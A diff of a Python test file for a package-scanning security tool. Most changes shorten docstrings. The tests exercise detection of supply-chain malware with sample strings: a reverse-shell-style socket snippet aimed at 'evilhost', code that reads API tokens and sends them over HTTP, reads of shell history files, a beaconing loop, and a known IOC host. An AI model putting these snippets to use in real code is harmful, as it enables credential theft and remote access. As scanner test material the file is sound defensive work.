@@ -1,5 +1,4 @@
-"""Regression tests for `scripts/scan_packages.py`, driving the offline
-`scan_archive` helper against fixtures under `tests/security/fixtures/`."""
+# SPDX-License-Identifier: AGPL-3.0-only
 
 from __future__ import annotations
 
@@ -28,18 +27,7 @@ def test_fixture_files_exist():
 
 
 def test_no_archive_fixture_is_committed():
-    """The archives are built at session start, never committed.
-
-    Two of them embed the May-12 IOC literal, which makes them true positives for other vendors:
-    on VirusTotal `malicious_sdist.tar.gz` scores 2/60 and `malicious_wheel.whl` 2/65 (Tencent,
-    Rising), and their presence in GitHub's repository archive is what makes Panda report
-    `Exploit/CVE-2014-6271` against `unsloth-main.zip`. unslothai/unsloth#10060 took the test tree
-    out of the PyPI artifacts, but a repository archive contains tests by construction, so the only
-    way those detections stop is for the archives not to be in git (discussion #9577).
-
-    `git ls-files` rather than a directory listing: the files are present on disk in every run,
-    because `tests/security/conftest.py` builds them. What must stay empty is the index.
-    """
+    """Archives are built at session start, never committed: antivirus vendors flag them in git (#9577)."""
     tracked = subprocess.run(
         ["git", "ls-files", "--", "tests/security/fixtures"],
         cwd = REPO_ROOT,
@@ -63,7 +51,6 @@ def test_no_archive_fixture_is_committed():
 
 
 def test_fixture_bytes_are_deterministic(tmp_path):
-    """Re-running `_build.py` must produce byte-identical archives (deterministic builds)."""
     expected: dict[str, str] = {}
     for name in ("malicious_wheel.whl", "clean_wheel.whl", "malicious_sdist.tar.gz"):
         expected[name] = hashlib.sha256((FIXTURES / name).read_bytes()).hexdigest()
@@ -176,12 +163,11 @@ def test_re_may12_ioc_catches_each_literal():
     reason = "Fork 1 (RE_MAY12_IOC integration) not merged yet",
 )
 def test_may12_ioc_caught_by_scan_archive():
-    """Wired into check_py_file, the malicious wheel's setup.py must flag the May-12 IOC string."""
     findings = sp.scan_archive(
         str(FIXTURES / "malicious_wheel.whl"),
         "malicious_fixture",
     )
-    # IOC built at runtime so CodeQL's url-substring-sanitization rule does not false-positive.
+    # Built at runtime so CodeQL's url-substring-sanitization rule does not false-positive.
     _ioc_host = "git-tanstack." + "com"
     _ioc_drop = "transformers." + "pyz"
     hit = any(
@@ -197,9 +183,6 @@ def test_may12_ioc_caught_by_scan_archive():
 
 
 def test_scan_packages_pip_download_failure_propagates(tmp_path):
-    """A pip download failure must exit 2 (SCAN INCOMPLETE), not `0 findings, exit 0`.
-
-    Feeds an unresolvable spec; the name is long/random so it can't resolve on any index."""
     script = REPO_ROOT / "scripts" / "scan_packages.py"
     assert script.is_file(), script
     unresolvable = "pkg-that-does-not-exist-0123456789-fork-c-silentfail==0.0.0"
@@ -255,9 +238,8 @@ def test_index_specs_still_reach_pip():
 
 
 def test_archive_corruption_produces_critical_finding(tmp_path):
-    """SF1: a corrupted wheel (once silently skipped) must yield a CRITICAL `archive_corrupted`."""
     bad = tmp_path / "broken-0.0.1-py3-none-any.whl"
-    bad.write_bytes(b"X")  # 1-byte "wheel" -- not a valid zip container
+    bad.write_bytes(b"X")
     findings = sp.scan_archive(str(bad), "broken_fixture")
     assert findings, "scan_archive returned 0 findings on corrupt wheel"
     corrupted = [f for f in findings if f.check == "archive_corrupted"]
@@ -330,7 +312,6 @@ def test_check_py_file_ignores_docstring_only_iocs():
 
 
 def test_extract_evidence_multiline_reports_line():
-    # A cross-line DOTALL match must still yield evidence so the baseline entry is reviewable.
     content = "a = 1\ntime.sleep(\n    600\n)\n"
     ev = sp._extract_evidence(content, sp.RE_ANTI_ANALYSIS)
     assert ev and ev.startswith("L"), ev
@@ -350,7 +331,7 @@ def test_anti_analysis_no_longer_flags_cross_platform_code():
 
 
 def test_proc_self_status_read_flags_anti_analysis():
-    # The old `\b/proc/self/status\b` was unsatisfiable (\b next to '/'); the lookbehind fixes it.
+    # `\b` next to '/' can never match, so the regex needs a lookbehind here.
     payload = (
         "import subprocess\n"
         "with open('/proc/self/status') as fh:\n"
@@ -370,12 +351,11 @@ def test_proc_self_status_pattern_is_live():
         "path = '/proc/self/status'",
     ):
         assert sp.RE_ANTI_ANALYSIS.search(s), s
-    # A bare cross-platform OS check must still NOT match anti-analysis.
     assert not sp.RE_ANTI_ANALYSIS.search("if platform.system() == 'Linux': pass")
 
 
 def test_fs_enum_does_not_flag_the_word_history():
-    # `\bhistory\b.*\bread\b` under DOTALL spanned whole files and flagged httpx, urllib3, torch.
+    # An unanchored history-then-read match under DOTALL flagged httpx, urllib3 and torch.
     for s in (
         "history: list[Response] | None = None\n\ndef read(self): pass\n",
         "from IPython.core.history import HistoryManager\n\ndef read(): pass\n",
@@ -386,7 +366,6 @@ def test_fs_enum_does_not_flag_the_word_history():
 
 
 def test_fs_enum_still_flags_real_history_file_reads():
-    # `\b\.bash_history\b` could never match (\b between two non-word chars), so these were missed.
     for s in (
         'open(os.path.expanduser("~/.bash_history")).read()',
         "p = Path.home() / '.zsh_history'",
@@ -422,7 +401,6 @@ def test_baseline_key_version_stable_but_path_specific():
     a = _mk(sp.CRITICAL, "requests", "requests-2.32.5/requests/sessions.py", "X")
     b = _mk(sp.CRITICAL, "Requests", "requests-3.0.0/requests/sessions.py", "X")
     assert sp._finding_key(a) == sp._finding_key(b)
-    # Same basename in a different path -> different key (no over-suppression).
     c = _mk(sp.CRITICAL, "requests", "requests-2.32.5/requests/vendor/sessions.py", "X")
     assert sp._finding_key(a) != sp._finding_key(c)
 
@@ -454,14 +432,7 @@ def test_baseline_key_line_shift_stable_but_code_specific():
 
 
 def test_annotation_only_network_entries_are_digest_pinned():
-    """A baselined finding whose network evidence is only type annotations must pin the file.
-
-    RE_NETWORK matches ``httpx2.Client`` where it appears in a signature, but not a call
-    through an instance, so ``client.post(..., data=api_key)`` appended to one of these
-    files contributes no evidence: the evidence hash is unchanged and the entry would go
-    on suppressing it. Pinning the file digest is what makes any edit reopen the finding,
-    which is the property _load_baseline documents for exactly this shape.
-    """
+    """Annotation-only network evidence misses new instance calls, so these entries must pin the file digest."""
     import json
     import pathlib
 
@@ -488,29 +459,7 @@ def test_annotation_only_network_entries_are_digest_pinned():
 
 
 def test_context_dependent_unsloth_zoo_findings_are_digest_pinned():
-    """Require a new review when context around an approved finding changes.
-
-    These three findings sit in files whose matched lines are benign on their own,
-    so the approval has to be for the file as it was reviewed, not for the lines.
-    `_partition_baseline` gives that: an entry carrying `file_sha256` only suppresses
-    while the file still hashes to a pinned value, so any edit reopens it. What this
-    guards is that each of the three keeps a pinned approval -- dropping the pin
-    turns it into a line-matched approval that a later payload in the same file
-    would ride.
-
-    A (file, check) pair can hold several entries, one per revision of the matched
-    lines that a release has shipped. compiler.py already carries four. Three of them
-    are superseded and unpinned, and those are grandfathered by evidence hash below;
-    any variant added from here on has to be pinned, because an unpinned one
-    suppresses the finding whatever the file contains.
-
-    It used to also duplicate each approved digest as a literal here, which pinned
-    nothing extra (whoever edits the baseline can edit this file in the same commit)
-    and cost a red `main`: #10187 re-approved unsloth-zoo 2026.8.17 and moved the
-    baseline copy, the copy here was left behind, and the disagreement took
-    `Repo tests (CPU)` and `workflow-trigger lint` down on every open PR until
-    someone noticed. The digest belongs in the baseline, once.
-    """
+    """These approvals must stay digest-pinned; do not duplicate the digests here (#10187 broke main)."""
     import json
     import pathlib
     import re
@@ -539,7 +488,6 @@ def test_context_dependent_unsloth_zoo_findings_are_digest_pinned():
             "unsloth_zoo/temporary_patches/moe_utils.py",
             "Advanced obfuscation (marshal/compile/zlib) + exec/eval",
         ),
-        # Pinned like compiler.py: it imports modules by name and execs, so matches say little.
         (
             "unsloth_zoo/mlx/loader.py",
             "Advanced obfuscation (marshal/compile/zlib) + exec/eval",
@@ -550,8 +498,7 @@ def test_context_dependent_unsloth_zoo_findings_are_digest_pinned():
             "Advanced obfuscation (marshal/compile/zlib) + exec/eval",
         ),
     }
-    # Superseded compiler.py evidence hashes, frozen by construction, so unpinned is safe.
-    # Anything else must be pinned: an unpinned variant suppresses for any file contents.
+    # Superseded compiler.py hashes may stay unpinned; new variants must be pinned.
     GRANDFATHERED_UNPINNED = {
         "ec1875fd32d00fe885e566ebda75163e46e838ca31020abb57e0991892c2bdf7",
         "d8dabff7099fd84e1276c932c7bb70ba273333e5708eb149fec6a6130856085d",
@@ -586,7 +533,6 @@ def test_context_dependent_unsloth_zoo_findings_are_digest_pinned():
 
 
 def test_context_dependent_unsloth_zoo_pins_reopen_on_other_file_changes():
-    """Unchanged matched lines cannot approve a changed surrounding file."""
     import json
     import pathlib
 
@@ -643,32 +589,7 @@ def test_context_dependent_unsloth_zoo_pins_reopen_on_other_file_changes():
 
 
 def test_the_hf_backoff_suppression_is_narrow():
-    """The huggingface-hub `http_backoff` allowlist must not cover a second loop.
-
-    Security audit went red on every main commit from fc325f431 onward with one
-    un-baselined CRITICAL, "C2 polling/beaconing loop detected" in
-    huggingface_hub/utils/_http.py. No repo commit caused it: the resolved
-    huggingface-hub moved off the 0.x line, and 1.26.1, 1.27.0 and 1.28.0 all carry
-    the loop while 0.36.2 does not.
-
-    It is `http_backoff`: a bounded retry that counts `nb_tries` against
-    `max_retries`, sleeps with exponential backoff between attempts, and raises
-    once the budget is spent. RE_C2_POLLING is `while True .* sleep .* requests\.`
-    under re.DOTALL, so it cannot tell that shape apart from a real beacon, which
-    is why the file is allowlisted rather than the check weakened.
-
-    This file now carries four entries for the same check -- L298, L461, L462 and
-    L461 again -- one per revision of that loop that huggingface-hub has shipped.
-    That is the mechanism working as designed, not drift: the key is digest-pinned,
-    so every edit to the loop reopens the finding and asks for a fresh review. The
-    cost is that a hub release touching those thirty lines turns Security audit red
-    until someone looks. Worth knowing before treating the next one as a break.
-
-    Allowlisting a CRITICAL in a file that already speaks HTTP is the part worth
-    guarding. Each entry has to keep suppressing exactly the loop it was reviewed
-    against, so a payload appended to the same file and check reopens the finding
-    rather than inheriting the suppression.
-    """
+    """http_backoff is a bounded retry; its digest-pinned entries must reopen on any edit to the file."""
     import json
     import pathlib as _pathlib
 
@@ -734,13 +655,7 @@ def test_the_hf_backoff_suppression_is_narrow():
 
 
 def test_network_check_sees_httpx2():
-    """httpx2 is a separate import name, not a submodule of httpx.
-
-    openai 3.0.0 requires httpx2 and routes every call through it. While the network
-    check matched only ``httpx.``, the SDK's own HTTP was invisible to each combined
-    check that needs a network half, so reading OPENAI_API_KEY next to an httpx2 call
-    did not register as secrets-plus-network at all.
-    """
+    """httpx2 is a separate import name, not a submodule of httpx."""
     for call in ("httpx2.get(u)", "httpx2.post(u)", "httpx2.Client()", "httpx2.AsyncClient()"):
         assert sp.RE_NETWORK.search(call), call
     for call in ("httpx.get(u)", "httpx.Client()"):
@@ -750,7 +665,6 @@ def test_network_check_sees_httpx2():
 
 
 def test_httpx2_secrets_plus_network_is_one_finding():
-    """The combined check has to fire on a file that reads a secret and calls httpx2."""
     src = 'import os, httpx2\nk = os.environ.get("OPENAI_API_KEY")\nhttpx2.Client().get(u)\n'
     assert sp.RE_NETWORK.search(src)
     assert sp.RE_ENV_HARVEST.search(src)
@@ -798,15 +712,14 @@ def test_extract_evidence_caps_long_line_but_binds_tail():
     pad = "# " + " " * 300
     line = "requests.get('http://a')  " + pad + marker
     ev = sp._extract_evidence(line + "\n", sp.RE_NETWORK)
-    assert marker not in ev  # tail past the cap is not shown verbatim
-    assert "sha256:" in ev  # but it is pinned by a digest
+    assert marker not in ev
+    assert "sha256:" in ev
     assert len(ev) < len(line)
     base = sp._extract_evidence("requests.get('http://a')  " + pad + "x\n", sp.RE_NETWORK)
     assert sp._evidence_hash(ev) != sp._evidence_hash(base)
 
 
 def test_extract_evidence_binds_call_continuation_past_12_lines():
-    # Calls longer than the old 12-line continuation cap must still bind later arguments.
     head = "requests.post('http://h',\n"
     middle = "".join(f"    opt{i} = ({i}),\n" for i in range(20))
     old = head + middle + "    data = {'x': 'old'},\n)\n"
@@ -900,13 +813,13 @@ def test_extract_evidence_fallback_line_numbers_are_correct():
     content = "x = 1\ny = 2\nwhile True:\n    time.sleep(60)\n    requests.get('http://a/old')\n"
     e1 = sp._extract_evidence(content, sp.RE_C2_POLLING)
     e2 = sp._extract_evidence(content.replace("/old", "/evil"), sp.RE_C2_POLLING)
-    assert "L3" in e1  # the while-True loop starts on line 3, not line 1
+    assert "L3" in e1
     assert sp._evidence_hash(e1) != sp._evidence_hash(e2)
 
 
 def test_large_js_bundle_pins_whole_content_when_other_finding_fires():
     obf = "var _0xabcd = function(){};\n"
-    pad = "// filler\n" * 11000  # push the file over the 100 KB large-bundle bar
+    pad = "// filler\n" * 11000  # Over the 100 KB large-bundle bar.
     fo = sp.check_js_file(obf + pad + "var payload = 'old';\n", "pkg/bundle.js", "pkg")
     fn = sp.check_js_file(obf + pad + "var payload = 'evil';\n", "pkg/bundle.js", "pkg")
     co = [f for f in fo if "hex-var obfuscation" in f.check][0]
@@ -1041,7 +954,6 @@ def test_extract_evidence_records_multiline_after_oneline():
 
 
 def test_extract_evidence_giant_span_binds_full_interior():
-    # A giant DOTALL span is bound by a digest of its full content, not just its anchors.
     gap = "\n".join(f"    x = {i}" for i in range(70))
     base = "import socket\nsock.connect(addr)\n" + gap + "\nos.dup2(fd, 0)\nsubprocess.Popen(cmd)\n"
     injected = base.replace("    x = 35", "    x = 35\n    sock.connect(evilhost)")
@@ -1050,7 +962,7 @@ def test_extract_evidence_giant_span_binds_full_interior():
     assert "sha256:" in ea
     assert sp._evidence_hash(ea) != sp._evidence_hash(ei)
     shifted = sp._extract_evidence("\n\n" + base, sp.RE_REVERSE_SHELL)
-    assert sp._evidence_hash(ea) == sp._evidence_hash(shifted)  # pure shift stable
+    assert sp._evidence_hash(ea) == sp._evidence_hash(shifted)
 
 
 def test_extract_evidence_giant_span_appended_payload_reopens():
@@ -1080,7 +992,7 @@ def test_hidden_payload_binds_visible_exec_trigger():
 
 
 def test_js_finding_pins_full_content_digest():
-    # JS findings pin the full file digest: a backtick template can close the bracket span early.
+    # A backtick template can close the bracket span early, so JS pins the full file digest.
     old = "window.ethereum.request(`tpl with ) paren`,\n  {method: 'eth', body: 'OLD'})\n"
     new = "window.ethereum.request(`tpl with ) paren`,\n  {method: 'eth', body: 'EVIL'})\n"
     fo = [f for f in sp.check_js_file(old, "p/w.js", "p") if "Web3" in f.check][0]
@@ -1283,7 +1195,7 @@ def test_dns_exfil_combo_binds_other_side():
 
 
 def test_large_js_bundle_finding_is_content_bound():
-    big_a = "var x = 1;\n" * 20000  # ~200 KB, benign
+    big_a = "var x = 1;\n" * 20000
     big_b = big_a + "var exfil = 2;\n"
     ja = [f for f in sp.check_js_file(big_a, "pkg/bundle.js", "pkg") if "JS bundle" in f.check]
     jb = [f for f in sp.check_js_file(big_b, "pkg/bundle.js", "pkg") if "JS bundle" in f.check]
@@ -1403,7 +1315,6 @@ def test_hidden_payload_survives_visible_decoy():
 
 
 def test_comment_only_network_exec_not_flagged():
-    # Comment-only tokens are not executable by exec(), so this must stay clean.
     src = (
         "code = 'x = 1'\n"
         "exec(code)\n"
@@ -1461,7 +1372,7 @@ def test_write_baseline_roundtrip_only_crit_high(tmp_path):
     findings = [
         _mk(sp.CRITICAL, "p", "a.py", "c1"),
         _mk(sp.HIGH, "p", "b.py", "c2"),
-        _mk(sp.MEDIUM, "p", "c.py", "c3"),  # MEDIUM excluded from baseline
+        _mk(sp.MEDIUM, "p", "c.py", "c3"),
     ]
     sp._write_baseline(str(bl), findings)
     keys = sp._load_baseline(str(bl))
@@ -1484,10 +1395,6 @@ def test_load_baseline_rejects_non_list_entries(tmp_path, capsys):
 
 
 def test_committed_baseline_suppresses_known_but_not_a_new_payload():
-    """End-to-end against the shipped allowlist: a reviewed benign finding stays
-    suppressed, but a NEW malicious payload in the same baselined file/check is
-    not (closes the supply-chain bypass where a future botocore/utils.py payload
-    rode the existing CRITICAL entry)."""
     import json
 
     baseline_path = REPO_ROOT / "scripts" / "scan_packages_baseline.json"
@@ -1519,8 +1426,7 @@ def test_committed_baseline_suppresses_known_but_not_a_new_payload():
 
 
 def test_committed_baseline_entries_all_carry_evidence_hash():
-    """Every shipped entry must pin an evidence_hash; an entry without one would
-    silently fall back to the coarse legacy match for that file/check."""
+    """An entry without evidence_hash falls back to the coarse legacy match."""
     import json
 
     baseline_path = REPO_ROOT / "scripts" / "scan_packages_baseline.json"
@@ -1535,8 +1441,6 @@ def test_committed_baseline_entries_all_carry_evidence_hash():
 
 
 class _FakeResp:
-    """Minimal urlopen() context-manager stand-in."""
-
     def __init__(
         self,
         data: bytes = b"",
@@ -1603,13 +1507,12 @@ def test_requires_dist_skips_extras():
         [],
         requires = [
             "numpy (>=1.20)",
-            "torch ; extra == 'dev'",  # optional extra -> skipped
-            "pyyaml>=5 ; python_version >= '3.8'",  # non-extra marker -> kept
-            "payload>=1 ; extra != 'dev'",  # default-true marker -> kept
+            "torch ; extra == 'dev'",
+            "pyyaml>=5 ; python_version >= '3.8'",
+            "payload>=1 ; extra != 'dev'",
         ],
     )
     specs = sp._requires_dist_names(meta)
-    # Version constraints are preserved so a pinned dep is fetched, not latest.
     assert "numpy>=1.20" in specs
     assert "pyyaml>=5" in specs
     assert "payload>=1" in specs
@@ -1617,16 +1520,14 @@ def test_requires_dist_skips_extras():
 
 
 def test_marker_holds_by_default():
-    # Optional only when the extra is the sole gate.
     assert sp._marker_holds_by_default("extra == 'dev'") is False
     assert sp._marker_holds_by_default('extra == "dev"') is False
     assert sp._marker_holds_by_default("extra != 'dev'") is True
     assert sp._marker_holds_by_default("python_version >= '3.8' or extra == 'dev'") is True
     assert sp._marker_holds_by_default("") is True
-    # Platform markers are kept: the package may install on another target than the scanner's.
+    # Platform markers are kept: the install target may differ from the scanner's.
     assert sp._marker_holds_by_default("sys_platform == 'win32'") is True
     assert sp._marker_holds_by_default("python_version == '3.13'") is True
-    # ...but AND-ed with an extra they still need the extra: no target installs these by default.
     assert sp._marker_holds_by_default("sys_platform == 'win32' and extra == 'gpu'") is False
     assert sp._marker_holds_by_default('extra == "dev" and python_version >= "3.9"') is False
     assert (
@@ -1646,9 +1547,6 @@ def test_marker_holds_by_default():
 
 
 def test_requires_dist_recovery_does_not_pull_a_dev_extra():
-    """loguru 0.7.3 gates its whole dev toolchain on `extra == "dev" and python_version ...`.
-    When its tree failed to co-resolve, the recovery path scanned pytest, tox, sphinx, mypy and
-    pre-commit as if a default install pulled them, and their findings failed the extras shard."""
     meta = _meta(
         [],
         requires = [
@@ -1663,7 +1561,7 @@ def test_requires_dist_recovery_does_not_pull_a_dev_extra():
 
 
 def test_requires_dist_for_fails_closed_on_missing_pin_metadata(monkeypatch):
-    # Unfetchable pinned metadata recovers nothing rather than the latest release's deps.
+    # Unfetchable pinned metadata must not fall back to the latest release's deps.
     project = _meta([], requires = ["latestdep==9.9.9"])
     monkeypatch.setattr(sp, "_pypi_json", lambda name, version = None: None if version else project)
     assert sp._requires_dist_for("oldpkg", "1.0.0", project) == []
@@ -1691,7 +1589,7 @@ def test_release_files_pinned_missing_fails_closed():
         [_f("sdist", "x-2.0.0.tar.gz", "https://files.pythonhosted.org/x-2.0.0.tar.gz")],
         version = "2.0.0",
     )
-    assert sp._release_files(meta, "9.9.9") == []  # missing pin -> empty, not latest
+    assert sp._release_files(meta, "9.9.9") == []
     assert sp._release_has_wheel(meta, "9.9.9") is False
     assert sp._release_files(meta, "2.0.0")
     assert sp._release_files(meta, None)
@@ -1742,7 +1640,6 @@ def test_download_sdist_direct_size_cap(tmp_path, monkeypatch):
 
 
 def test_per_spec_genuine_failure_is_recorded_error(tmp_path, monkeypatch):
-    # A spec that fails pip but HAS a wheel on PyPI is a genuine error (-> exit 2).
     class _Proc:
         returncode = 1
         stderr = "ResolutionImpossible"
@@ -1761,7 +1658,6 @@ def test_per_spec_genuine_failure_is_recorded_error(tmp_path, monkeypatch):
 
 
 def test_per_spec_sdist_only_is_not_error(tmp_path, monkeypatch):
-    # sdist-only spec: pip fails, PyPI shows no wheel -> direct fetch, no error.
     class _Proc:
         returncode = 1
         stderr = "No matching distribution"
@@ -1832,12 +1728,7 @@ def test_run_fix_uses_first_archive_path(monkeypatch):
 
 
 def test_pinned_baseline_entry_only_covers_the_reviewed_file(tmp_path):
-    """A file_sha256 pin reopens the finding when anything else in the file changes.
-
-    The evidence for an env-harvest + network finding records the urlopen call but
-    not the destination, so a release that repoints the endpoint at an attacker host
-    keeps the same evidence hash. Pinning binds the entry to the reviewed bytes.
-    """
+    """Evidence omits the destination URL, so only a file_sha256 pin catches a repointed endpoint."""
     bl = tmp_path / "bl.json"
     check = "Harvests environment variables/secrets AND makes network calls"
     reviewed = _mk(sp.CRITICAL, "unsloth-zoo", "z/health.py", check, "Env: L1: token")
@@ -1861,7 +1752,6 @@ def test_pinned_baseline_entry_only_covers_the_reviewed_file(tmp_path):
 
 
 def test_unpinned_baseline_entry_is_content_agnostic(tmp_path):
-    """Entries without file_sha256 keep the pre-existing behaviour."""
     bl = tmp_path / "bl.json"
     f = _mk(sp.CRITICAL, "p", "a.py", "c1", "L1: x")
     f.file_sha256 = "a" * 64
@@ -1876,7 +1766,6 @@ def test_unpinned_baseline_entry_is_content_agnostic(tmp_path):
 
 
 def test_write_baseline_preserves_an_existing_pin(tmp_path):
-    """Regenerating must not silently widen a pinned entry back to any content."""
     bl = tmp_path / "bl.json"
     f = _mk(sp.CRITICAL, "p", "a.py", "c1", "L1: x")
     f.file_sha256 = "a" * 64
@@ -1891,9 +1780,7 @@ def test_write_baseline_preserves_an_existing_pin(tmp_path):
 
 
 def test_write_baseline_keeps_a_pinned_site_pinned_when_its_evidence_changes(tmp_path):
-    """A release that edits the matched lines at a pinned site gives the finding a new
-    evidence hash. The re-approval must still carry the file digest: unpinned, the new
-    variant would suppress the finding for any file contents (#12884 wrote one)."""
+    """An unpinned re-approval would suppress the finding for any file contents (#12884)."""
     bl = tmp_path / "bl.json"
     old = _mk(sp.HIGH, "p", "a.py", "c1", "L1: x")
     old.file_sha256 = "a" * 64
@@ -1910,12 +1797,10 @@ def test_write_baseline_keeps_a_pinned_site_pinned_when_its_evidence_changes(tmp
     sp._write_baseline(str(out), [changed, fresh], source = str(bl))
     by_file = {e["file"]: e for e in json.loads(out.read_text(encoding = "utf-8"))["entries"]}
     assert by_file["a.py"]["file_sha256"] == "b" * 64
-    # A site never reviewed under a pin keeps the old default.
     assert "file_sha256" not in by_file["b.py"]
 
 
 def test_check_py_file_stamps_the_file_digest():
-    """Findings carry the digest the pin is matched against."""
     src = 'import requests\nimport os\nt = os.environ["HF_TOKEN"]\nrequests.get("http://x", headers={"a": t})\n'
     findings = sp.check_py_file(src, "p/a.py", "p")
     assert findings, "expected at least one finding"
@@ -1924,9 +1809,7 @@ def test_check_py_file_stamps_the_file_digest():
 
 
 def test_the_shipped_baseline_hashes_match_their_evidence():
-    """A hand-added entry with a stale `evidence_hash` suppresses nothing: the key
-    is the hash, not the evidence text beside it, so the finding stays red and the
-    entry reads as a review that happened. Recompute every one of them."""
+    """Suppression keys on evidence_hash, so a stale hash beside edited evidence suppresses nothing."""
     import json
     import pathlib
 
@@ -1942,11 +1825,7 @@ def test_the_shipped_baseline_hashes_match_their_evidence():
 
 
 def _baseline_key(entry):
-    """The scanner's OWN key, not the raw fields: `_load_baseline` normalizes the
-    package name and strips an sdist's version-carrying archive root, so
-    `huggingface_hub` and `huggingface-hub`, or `foo-1.0/foo/a.py` and `foo/a.py`,
-    collapse to one runtime entry while a raw comparison sees two and reports
-    nothing."""
+    """Use the scanner's own key: _load_baseline normalizes package names and sdist roots."""
     return (
         sp._norm_pkg(entry.get("package") or ""),
         sp._relpath_in_package(entry.get("file") or ""),
@@ -1956,15 +1835,7 @@ def _baseline_key(entry):
 
 
 def _baseline_duplicates(entries):
-    """Keys whose entries say the same thing twice, or contradict each other.
-
-    Sharing a key is not itself an error: `_load_baseline` unions the pins under
-    one key into a set, so two reviewed versions with identical evidence but
-    different surrounding bytes are the supported way to approve both exact files.
-    What has no reading is a pin repeated verbatim, or an unpinned entry sitting
-    beside a pinned one -- unpinned wins there, so every pin next to it is inert
-    and reads as a narrower approval than the baseline actually grants.
-    """
+    """Distinct pins may share a key; repeated pins, or unpinned beside pinned, are errors."""
     groups = {}
     for entry in entries:
         groups.setdefault(_baseline_key(entry), []).append(entry.get("file_sha256") or None)
@@ -1976,8 +1847,6 @@ def _baseline_duplicates(entries):
 
 
 def test_the_shipped_baseline_has_no_duplicate_keys():
-    """Two entries saying the same thing means one of them was reviewed against
-    code that is no longer there, and nothing says which."""
     import json
     import pathlib
 
@@ -1988,9 +1857,6 @@ def test_the_shipped_baseline_has_no_duplicate_keys():
 
 
 def test_two_reviewed_versions_may_share_a_key_with_distinct_pins(tmp_path):
-    """The representation `_load_baseline` exists to support: one evidence string
-    approved for exactly two file contents. Rejecting it would force the entry to
-    be widened to an unpinned suppression, which approves strictly more."""
     import json
 
     same = dict(
@@ -2031,9 +1897,6 @@ def test_a_key_that_says_the_same_thing_twice_is_still_a_duplicate(pins):
 
 
 def test_the_duplicate_check_sees_through_normalization(tmp_path):
-    """Two entries that differ only in the ways `_load_baseline` normalizes away
-    are one runtime key, so a raw field comparison reports nothing and leaves
-    exactly the review ambiguity the check exists to catch."""
     import json
 
     same = dict(
@@ -2057,13 +1920,6 @@ def test_the_duplicate_check_sees_through_normalization(tmp_path):
 
 
 def test_the_pool_worker_returns_what_the_serial_call_returns():
-    """`_scan_one` is the only thing the pool runs, so it must be `scan_archive`.
-
-    It also swallows the archive-limit `[WARN]` lines and hands them back, so the
-    caller can print them in task order instead of whenever a worker happened to
-    reach them. Pin both halves: identical findings, and stderr captured rather
-    than leaked.
-    """
     for name in ("malicious_wheel.whl", "clean_wheel.whl", "malicious_sdist.tar.gz"):
         archive = str(FIXTURES / name)
         captured, findings = sp._scan_one((archive, "fixture"))
@@ -2072,15 +1928,7 @@ def test_the_pool_worker_returns_what_the_serial_call_returns():
 
 
 def _oversized_member_wheel(path):
-    """A wheel whose declared member size trips the scanner's per-file cap.
-
-    Written rather than committed: the member is 70 MB of zeros, which deflates
-    to a few KB, so the archive on disk is small but `info.file_size` is well
-    over HARD_MAX_FILE_BYTES and `iter_archive_files` emits its `[WARN]` skip.
-    That warning is the thing `_scan_one` captures and the caller replays in
-    order, so without it in the corpus the stderr half of the comparison below
-    would be comparing two empty strings.
-    """
+    """The 70 MB member of zeros trips the size cap, giving _scan_one a [WARN] to capture."""
     import zipfile
 
     with zipfile.ZipFile(path, "w", zipfile.ZIP_DEFLATED) as zf:
@@ -2092,22 +1940,7 @@ def _oversized_member_wheel(path):
 def test_scanning_in_parallel_finds_exactly_what_scanning_in_series_finds(
     tmp_path, monkeypatch, capsys
 ):
-    """The whole safety argument for the pool is that it changes nothing.
-
-    Drives `main()` over the same corpus at `--jobs 1` (serial branch) and
-    `--jobs 4` (pool branch) and demands byte-identical stdout and stderr.
-    `download_packages` is stubbed because the parallel loop sits behind it and
-    the real one needs PyPI.
-
-    The corpus is deliberately wide rather than the three committed fixtures:
-
-    - 24 archives, so completion order across 4 workers genuinely diverges from
-      submission order. `imap(chunksize=1)` yields in submission order, so this
-      is what makes the ordering claim real -- with only three instant archives
-      `imap_unordered` returns them in order anyway and the check proves nothing.
-    - one archive that trips the per-file size cap, so there is a `[WARN]` line
-      on stderr to compare. Otherwise the stderr assertion compares "" to "".
-    """
+    """24 archives make 4 workers finish out of order; one oversized member gives stderr a [WARN]."""
     import shutil
 
     def run(jobs):
@@ -2149,15 +1982,7 @@ def test_scanning_in_parallel_finds_exactly_what_scanning_in_series_finds(
 
 
 def test_a_stalled_pool_exits_2_not_1(tmp_path, monkeypatch, capsys):
-    """A dead worker is an incomplete scan, and incomplete scans exit 2.
-
-    Exit 1 already means "non-baselined CRITICAL or HIGH findings detected", so a
-    stall that exits 1 reports an infrastructure failure as a detected threat, and
-    skips the SCAN INCOMPLETE report that tells the operator coverage was lost.
-
-    The first version of the pool raised `SystemExit(<message>)`, which does exactly
-    that: CPython prints a non-integer SystemExit value and exits 1.
-    """
+    """A dead worker must exit 2 (incomplete); exit 1 means findings, as SystemExit(message) would give."""
     import shutil
 
     stage = tmp_path / "archives"
@@ -2204,16 +2029,7 @@ def test_a_stalled_pool_exits_2_not_1(tmp_path, monkeypatch, capsys):
 
 
 def _tomllib():
-    """`tomllib` is stdlib only on 3.11+ (PEP 680); below that, the tomli backport.
-
-    pyproject's requires-python is >=3.9 and testpaths is ["tests/security"], so a bare
-    `pytest` from the repo root collects this file on 3.9 and 3.10, where a plain
-    `import tomllib` is a ModuleNotFoundError rather than a test result. tomli is already
-    a declared dependency there (extras-no-deps.txt pins it for python_version < "3.11"),
-    and this is the same shape the rest of the suite already uses -- see
-    tests/python/test_windows_xformers_wheel_match.py and
-    tests/studio/install/test_install_node_prebuilt_logic.py.
-    """
+    """tomllib is 3.11+, but pytest may collect this file on 3.9/3.10, so fall back to tomli."""
     if sys.version_info >= (3, 11):
         import tomllib
         return tomllib
@@ -2221,7 +2037,6 @@ def _tomllib():
 
 
 def _supported_python_versions(root):
-    """Every `python_version` marker value pyproject's requires-python admits."""
     import re
 
     tomllib = _tomllib()
@@ -2235,14 +2050,7 @@ def _supported_python_versions(root):
 
 
 def _audited_requirements(root):
-    """(source, spec) for everything security-audit.yml feeds to the scanner.
-
-    Both halves, because the workflow has two. `audit-reqs/unsloth-deps.txt` is
-    generated from pyproject's `project.dependencies` plus the
-    `huggingfacenotorch` extra, and the rest are the studio requirement files
-    copied through a `git+` filter. Reading only the second half is how a pinned
-    package declared in pyproject goes unchecked.
-    """
+    """Covers both halves of security-audit.yml: pyproject dependencies and studio requirement files."""
     tomllib = _tomllib()
     for req in sorted((root / "studio" / "backend" / "requirements").glob("*.txt")):
         for lineno, raw in enumerate(req.read_text(encoding = "utf-8").splitlines(), 1):
